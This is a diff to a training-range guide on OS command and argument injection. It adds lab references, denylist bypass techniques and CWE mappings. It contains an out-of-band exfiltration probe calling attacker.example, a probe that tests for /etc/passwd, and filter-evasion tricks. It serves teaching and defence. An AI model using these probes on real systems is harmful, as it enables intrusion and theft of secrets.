@@ -56,31 +56,32 @@ quote a value for a POSIX shell, if a shell is unavoidable.
 
 ## 3. Detecting injection
 
-### Visible output (Labs 1, 2, 12)
+### Visible output (Labs 1, 2, 12; API labs 14, 17, 23, 31, 39, 50, 59)
 
 The application returns the command's output. Inject a harmless command (`id`, `whoami`, `echo
 marker-$((6*7))`) and look for its result. Arithmetic expansion is a good probe: `42` can only appear
 if a shell evaluated `$((6*7))`.
 
-### Blind injection (Labs 3, 4, 9, 10)
+### Blind injection (Labs 3, 4, 9, 10; API labs 22, 26, 30, 34, 40, 45, 53, 55)
 
 The command runs but its output never comes back. Useful signals:
 
 * **Time:** `sleep 5`, or `ping -c 6 127.0.0.1` where `sleep` is missing. Compare against a baseline and repeat
   with a different duration to rule out noise. In the range every command is killed after a bounded timeout
-  (10–20 s per operation), so delays are capped.
+  (10 s for most operations, 30 s at most), so delays are capped.
 * **Boolean / exit status:** when the application reflects success or failure (*Reachable*, *Succeeded*),
   `cond && true || false` turns any condition into one bit: `test -f /etc/passwd`, `[ "$(id -u)" = 0 ]`,
   `grep -q x file`.
-* **Output redirection:** write output somewhere the application later serves (Lab 4): a report archive,
-  an upload folder, a static directory, a log the UI displays.
+* **Output redirection:** write output somewhere the application later serves (Lab 4; API labs 15, 24, 32, 47,
+  60): a report archive, an upload folder, a static directory, a log the UI displays.
 * **Out-of-band:** DNS or HTTP callbacks (`nslookup $(whoami).attacker.example`). **Not available in this
   range on purpose**, because workers have no external network and no external DNS. In real assessments this is
   often the most reliable channel.
 * **Asynchronous / conditional:** when execution happens in a background job (Lab 9), the signal shows up
-  later in job state or duration. Keep the original command line valid, or the job status gives you away.
+  later in job state or duration. With only one bit per request, a script reads a secret character by
+  character (API labs 40, 45, 53, 55). Keep the original command line valid, or the job status gives you away.
 
-## 4. Argument injection is different (Labs 6, 7)
+## 4. Argument injection is different (Labs 6, 7; API labs 18, 28, 36, 41, 46, 52, 58)
 
 When an application calls a program **without a shell**, `;`, `|`, `$(…)` and quotes are plain characters
 in an argument. The attack surface moves to the program's own option parser:
@@ -91,6 +92,9 @@ in an argument. The attack surface moves to the program's own option parser:
 * If the code builds an argument vector by **splitting a string** (`cmd.split()`, Java
   `Runtime.exec(String)`), whitespace in the input creates **new arguments** (argument boundary
   manipulation).
+* A denylist of option names misses the forms a parser also accepts: GNU long options can be abbreviated
+  (`--to-comm=` for `--to-command=`, Lab 41), and short options take attached values (`-fconf/resolver.tsig`
+  is `-f conf/resolver.tsig`, Lab 58).
 
 This is **CWE-88** (argument injection). Many dangerous options ultimately start a shell themselves (zip's
 `-TT` uses `system()`, tar's `exec=` uses `/bin/sh -c`, ssh's ProxyCommand uses the user's shell), so the
@@ -99,7 +103,7 @@ impact is the same as CWE-78.
 Defences: build the vector element by element, put `--` before positional arguments, prefix relative
 names with `./`, allowlist values, and prefer native libraries.
 
-## 5. Second-order injection (Labs 8, 9)
+## 5. Second-order injection (Labs 8, 9; API labs 21, 27, 35, 38, 43, 48, 54, 62)
 
 Input is stored safely in one request and used unsafely in a later one, often by a different component
 (a scheduler, a report job, a maintenance script). Typical sources are saved filters, job definitions,
@@ -121,6 +125,11 @@ Validate and encode **where the data is used**, for that sink's grammar.
 | Block words (`cat`, `env`, …) | quote removal `pr''intenv`, backslashes `e\nv`, globbing `/usr/bin/print?nv` (Lab 12) |
 | Block `;` and <code>&#124;</code> on Windows | cmd.exe uses `&` (Lab 13) |
 | Unanchored regex | everything after the matching prefix (Lab 9) |
+| Rules that run before the input is normalised | full-width `；` and letters that NFKC turns into ASCII afterwards (Lab 39) |
+| Character filter on the raw XML body | CDATA sections, comments and `&gt;`, which the parser resolves after the filter (Lab 47) |
+| A rule bound to one namespace prefix | the same element under another prefix or a default namespace (Lab 50) |
+| Checks on the text as typed | escapes decoded later: dash's `echo` turns `\n` into a line break (Lab 49), bash prompt expansion turns `\044` into `$` (Lab 44), `printf %b` decodes octal escapes (Lab 61) |
+| Option-name denylist | abbreviated long options (Lab 41), attached short-option values (Lab 58) |
 
 A denylist must model the full grammar of the shell that will actually run the command, on every
 platform, including future versions. An allowlist only has to describe valid input. That is why every
@@ -131,14 +140,16 @@ secure implementation here uses allowlists **and** removes the shell.
 | CWE | Name | Where it applies |
 |---|---|---|
 | **CWE-78** | Improper Neutralization of Special Elements used in an OS Command ("OS Command Injection") | primary classification of every lab: user input changes which OS commands run |
-| **CWE-77** | Improper Neutralization of Special Elements used in a Command ("Command Injection") | parent of CWE-78; tagged where an explicit neutralisation step (denylist, quoting, filter) exists and fails: Labs 2, 10, 11, 12, 13 |
-| **CWE-88** | Improper Neutralization of Argument Delimiters in a Command ("Argument Injection") | Labs 6 and 7: no shell at the application level, the flaw is in argument construction |
-| CWE-526 | Cleartext Storage of Sensitive Information in an Environment Variable | Lab 12: the token leaked through the child environment |
+| **CWE-77** | Improper Neutralization of Special Elements used in a Command ("Command Injection") | parent of CWE-78; tagged where an explicit neutralisation step (denylist, quoting, filter) exists and fails: Labs 2, 10, 11, 12, 13, 43, 59, 61 |
+| **CWE-88** | Improper Neutralization of Argument Delimiters in a Command ("Argument Injection") | Labs 6, 7, 18, 28, 36, 41, 46, 52, 53, 58: no shell at the application level, the flaw is in argument construction |
+| CWE-526 | Cleartext Storage of Sensitive Information in an Environment Variable | Labs 12 and 37: a token leaked through a process environment |
+
+Each lab's manifest lists its other related CWEs (for example CWE-73, CWE-184 and CWE-209).
 
 ## 8. Impact
 
 Code execution as the service account typically leads to: reading configuration and secrets (Labs 2 and 12
-show this), tampering with files the application serves (Lab 4), pivoting to internal systems the server
+show this, and most Very Hard and Insane labs end with a signing key read from the worker), tampering with files the application serves (Lab 4), pivoting to internal systems the server
 can reach, persistence through scheduled jobs, and denial of service. Least privilege, network
 segmentation and read-only filesystems limit the blast radius. They are not fixes, but they are why the
 range's workers are built the way they are.
